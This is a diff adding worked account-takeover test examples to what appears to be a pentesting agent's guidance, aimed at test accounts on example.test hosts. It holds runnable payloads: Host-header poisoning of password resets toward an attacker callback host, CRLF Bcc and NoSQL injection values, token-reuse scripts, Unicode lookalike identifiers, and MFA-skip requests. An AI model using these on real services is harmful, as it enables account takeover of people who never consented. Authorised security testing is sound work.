@@ -76,6 +76,127 @@ Account takeover (ATO) is rarely one bug. It is a weak link somewhere in the ide
 - Linking based on an unverified email claim from the provider
 - `redirect_uri` or `state` weaknesses that leak codes or tokens (load `protocols/oauth`)
 
+## Practical Examples
+
+Replace `app.example.test`, the test accounts, and the field names with what the proxy shows. Every request below targets accounts you created for the test.
+
+### Host Header Poisoning in Password Reset
+
+Use a tagged OAST host as the attacker domain, so a click on the poisoned link (by the victim or a mail scanner) shows up as a hit:
+
+```bash
+ATTACKER=$(python3 /workspace/.strix/oast/oast.py url ato-reset)
+for h in "Host: $ATTACKER" "X-Forwarded-Host: $ATTACKER" "X-Host: $ATTACKER" "Forwarded: host=$ATTACKER"; do
+  curl -sk -o /dev/null -w "%{http_code}  $h\n" https://app.example.test/api/password/forgot \
+    -H "Content-Type: application/json" -H "$h" \
+    -d '{"email":"victim@yourdomain.test"}'
+done
+# Read the victim test mailbox: does the link point to $ATTACKER? Then:
+python3 /workspace/.strix/oast/oast.py poll --tag ato-reset
+```
+
+If plain `Host` is rejected, also try a duplicate `Host` header and an absolute request line (`POST https://app.example.test/api/password/forgot HTTP/1.1` with `Host: $ATTACKER`) via `repeat_request` or raw sockets.
+
+### Recipient Pollution
+
+```http
+POST /api/password/forgot HTTP/1.1
+Host: app.example.test
+Content-Type: application/json
+
+{"email":["victim@yourdomain.test","attacker@yourdomain.test"]}
+```
+
+Variants to try one at a time:
+
+```text
+email=victim@yourdomain.test&email=attacker@yourdomain.test
+email=victim@yourdomain.test,attacker@yourdomain.test
+email=victim@yourdomain.test%0d%0aBcc:attacker@yourdomain.test
+{"email":"victim@yourdomain.test","email":"attacker@yourdomain.test"}
+{"email":{"$ne":null}}   (NoSQL lookups: load nosql_injection)
+```
+
+Proof is a reset mail for the **victim's** account arriving in the **attacker's** mailbox.
+
+### Token Binding, Reuse, and Expiry
+
+```python
+import requests
+
+BASE = "https://app.example.test"
+s = requests.Session()
+s.verify = False
+
+# Token issued for the attacker account (copied from the attacker mailbox)
+attacker_token = "PASTE_TOKEN"
+
+# 1. Cross-account: attacker's token, victim's identifier
+r = s.post(f"{BASE}/api/password/reset", json={
+    "token": attacker_token,
+    "email": "victim@yourdomain.test",   # also try user_id / username fields
+    "password": "Str1x-test-only!",
+})
+print("cross-account", r.status_code, r.text[:200])
+
+# 2. Reuse: the same token a second time after a successful reset
+r = s.post(f"{BASE}/api/password/reset", json={"token": attacker_token, "password": "Str1x-again!"})
+print("reuse", r.status_code, r.text[:200])
+```
+
+Also request two tokens in a row and check whether the first still works, and whether a token from yesterday's mail is still accepted.
+
+### Token Predictability
+
+Collect a handful of tokens for your own account and compare them:
+
+```python
+tokens = ["...", "...", "..."]  # from consecutive reset mails, same account
+for t in tokens:
+    print(len(t), "digits only" if t.isdigit() else "", t)
+# Red flags: numeric and short (<= 8), shared prefixes, values that grow with time,
+# hex strings that equal md5/sha1(email + timestamp). Check the last with hashlib.
+```
+
+A 6-digit code is only a finding if you show the server lets you try enough codes within its lifetime; measure the lockout with your own account before claiming it.
+
+### Identifier Collisions
+
+```text
+Victim@YourDomain.test        case
+victim@yourdomain.test%20     trailing space (URL-encoded)
+victim@yourdomain.test.       trailing dot in the domain
+vıctim@yourdomain.test        dotless i (U+0131), normalizes to "i" in some stacks
+victim+ato@yourdomain.test    plus alias
+ｖictim@yourdomain.test        fullwidth v (U+FF56)
+```
+
+Register (and separately, change your email to) each variant. A finding needs a concrete effect: the variant logs into, links to, or receives the reset for the victim account.
+
+### Session Persistence After Reset
+
+```bash
+# 1. Log in as the victim test account and keep the session and refresh token
+OLD_COOKIE='session=...'
+# 2. Reset the victim's password through the normal flow
+# 3. Replay the old session against an authenticated endpoint
+curl -sk -o /dev/null -w "%{http_code}\n" https://app.example.test/api/me -H "Cookie: $OLD_COOKIE"
+# 200 after the reset = old sessions survive; repeat with the refresh token and any API keys
+```
+
+### MFA Step Skipping
+
+After the password step, before entering the OTP, call what the app calls after MFA:
+
+```bash
+PRE_MFA='session=...'   # cookie issued after password, before OTP
+for path in /api/me /api/account/settings /dashboard; do
+  curl -sk -o /dev/null -w "%{http_code} $path\n" "https://app.example.test$path" -H "Cookie: $PRE_MFA"
+done
+```
+
+Then repeat the OTP submit with the response tampered in the proxy (`"mfa_required": false`, `"success": true`) to see whether only the client enforces MFA.
+
 ## Testing Methodology
 
 1. **Create two accounts** (attacker, victim) with mailboxes you control
